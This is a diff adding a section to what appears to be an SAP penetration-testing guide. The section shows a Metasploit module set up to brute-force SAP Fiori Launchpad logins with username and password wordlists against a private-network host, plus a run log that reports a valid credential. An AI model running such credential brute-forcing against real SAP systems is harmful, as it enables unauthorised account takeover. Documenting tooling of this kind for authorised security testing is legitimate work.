@@ -333,6 +333,33 @@ There is a Bruteforce tool available for the SAP Web GUI and SAP Fiori Launchpad
 [+] Username/Password found: security:Security123
 ```
 
+- Example of SAP Fiori Launchpad Bruteforce
+```bash
+Module options (auxiliary/sap/sap_web_bruteforce):
+
+   Name        Current Setting                          Required  Description
+   ----        ---------------                          --------  -----------
+   BRUTE_MODE  fiori                                    no        Which endpoint you want to attack (webgui/fiori)
+   PASS_FILE   /opt/wordlists_custom/sap_passwords.txt  yes       Wordlist with passwords
+   RHOSTS      192.168.77.4                             yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file
+                                                                  :<path>'
+   RPORT       50001                                    yes       Target port
+   SAP_CLIENT  001                                      no        Target SAP client
+   SAP_SID     A4H                                      yes       Target SAP SID
+   SSL         True                                     yes       use SSL (true/false)
+   TARGETURI   /sap/bc/ui2/flp                          yes       The base path
+   THREADS     1                                        yes       The number of concurrent threads (max one per host)
+   USER_FILE   /opt/wordlists_custom/sap_users.txt      yes       Wordlist with usernames 
+```
+```bash
+msf6 auxiliary(sap/sap_web_bruteforce) > run
+
+[*] Running for 192.168.230.30...
+[*] Valid credential ddic:Security123
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+```
+
 ### WebRFC (Websocket RFC / SOAP RFC)
 
 
